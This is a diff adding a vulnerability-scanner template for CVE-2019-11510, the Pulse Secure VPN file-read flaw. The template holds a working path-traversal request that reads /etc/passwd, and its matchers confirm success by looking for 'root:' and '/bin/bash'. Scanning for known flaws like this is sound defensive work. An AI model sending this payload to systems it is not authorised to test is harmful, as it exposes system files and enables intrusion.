@@ -1,0 +1,29 @@
+id: jaeles-pulse-vpn-lfi
+name: Pulse VPN LFI - cve-2019-11510
+severity: high
+tags:
+- common
+- cve
+- lfi
+- jaeles
+info:
+  imported-from: jaeles
+  cve-id: CVE-2019-11510
+requests:
+- method: GET
+  path:
+  - /dana-na/../dana/html5acc/guacamole/../../../../../../../etc/passwd?/dana/html5acc/guacamole/
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "root:") || contains(body, "root:"))
+  - type: dsl
+    dsl:
+    - (contains(header, "/bin/bash") || contains(body, "/bin/bash"))
